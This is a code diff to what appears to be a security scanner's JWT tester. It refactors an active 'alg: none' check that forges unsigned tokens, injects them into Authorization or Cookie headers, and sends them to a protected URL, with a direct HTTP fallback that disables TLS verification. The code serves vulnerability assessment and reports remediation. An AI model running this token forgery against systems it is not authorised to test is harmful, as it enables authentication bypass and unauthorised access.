@@ -160,41 +160,56 @@ class JWTTester:
             })
 
         # 3. Active 'alg: none' signature bypass verification
-        try:
-            from services.burp_mcp_client import burp_mcp_client
-            for variant in ("none", "None", "NONE"):
-                none_token = self.forge_alg_none_token(token, variant=variant)
-                tampered_headers = dict(self.auth_headers)
-                # Replace token in Authorization header or Cookie
-                if "Authorization" in tampered_headers and token in tampered_headers["Authorization"]:
-                    tampered_headers["Authorization"] = tampered_headers["Authorization"].replace(token, none_token)
-                elif "Cookie" in tampered_headers and token in tampered_headers["Cookie"]:
-                    tampered_headers["Cookie"] = tampered_headers["Cookie"].replace(token, none_token)
-                else:
-                    tampered_headers["Authorization"] = f"Bearer {none_token}"
+        for variant in ("none", "None", "NONE"):
+            none_token = self.forge_alg_none_token(token, variant=variant)
+            tampered_headers = dict(self.auth_headers)
+            # Replace token in Authorization header or Cookie
+            if "Authorization" in tampered_headers and token in tampered_headers["Authorization"]:
+                tampered_headers["Authorization"] = tampered_headers["Authorization"].replace(token, none_token)
+            elif "Cookie" in tampered_headers and token in tampered_headers["Cookie"]:
+                tampered_headers["Cookie"] = tampered_headers["Cookie"].replace(token, none_token)
+            else:
+                tampered_headers["Authorization"] = f"Bearer {none_token}"
 
+            resp_status = None
+            resp_body = ""
+            try:
+                from services.burp_mcp_client import burp_mcp_client
                 resp = burp_mcp_client.send_http1_request("GET", protected_url, headers=tampered_headers, timeout=6)
-                if resp.get("status_code") in (200, 201) and len(resp.get("body", "")) > 30:
-                    body_low = resp.get("body", "").lower()
-                    if "unauthorized" not in body_low and "invalid token" not in body_low and "login" not in body_low:
-                        findings.append({
-                            "name": "JWT 'alg: none' Signature Verification Bypass",
-                            "template_id": "jwt-alg-none-bypass",
-                            "severity": "CRITICAL",
-                            "matched_at": protected_url,
-                            "type": "jwt_vulnerability",
-                            "description": (
-                                f"The server accepted an unsigned JWT with 'alg: {variant}', "
-                                "allowing attackers to forge arbitrary authentication claims."
-                            ),
-                            "remediation": "Reject any JWT containing 'alg: none' or missing signatures in the verification library.",
-                            "proof": f"Server returned HTTP 200 OK for forged unsigned token ({variant}).",
-                            "details": {"variant_tested": variant, "status_code": resp.get("status_code")},
-                        })
-                        logger.warning(f"[JWT Alg:None Hit] Server accepted unsigned JWT on {protected_url}")
-                        break
-        except Exception as e:
-            logger.debug(f"[JWT Tester] Alg:none check note: {e}")
+                resp_status = resp.get("status_code")
+                resp_body = resp.get("body", "")
+            except Exception:
+                resp_status = None
+
+            if not resp_status or resp_status <= 0:
+                # Standalone HTTP fallback
+                try:
+                    import requests
+                    r = requests.get(protected_url, headers=tampered_headers, timeout=6, verify=False)
+                    resp_status = r.status_code
+                    resp_body = r.text
+                except Exception as e:
+                    logger.debug(f"[JWT Tester] Direct HTTP request note: {e}")
+
+            if resp_status in (200, 201) and len(resp_body) > 30:
+                body_low = resp_body.lower()
+                if "unauthorized" not in body_low and "invalid token" not in body_low and "login" not in body_low:
+                    findings.append({
+                        "name": "JWT 'alg: none' Signature Verification Bypass",
+                        "template_id": "jwt-alg-none-bypass",
+                        "severity": "CRITICAL",
+                        "matched_at": protected_url,
+                        "type": "jwt_vulnerability",
+                        "description": (
+                            f"The server accepted an unsigned JWT with 'alg: {variant}', "
+                            "allowing attackers to forge arbitrary authentication claims."
+                        ),
+                        "remediation": "Reject any JWT containing 'alg: none' or missing signatures in the verification library.",
+                        "proof": f"Server returned HTTP {resp_status} for forged unsigned token ({variant}).",
+                        "details": {"variant_tested": variant, "status_code": resp_status},
+                    })
+                    logger.warning(f"[JWT Alg:None Hit] Server accepted unsigned JWT on {protected_url}")
+                    break
 
         return findings
 
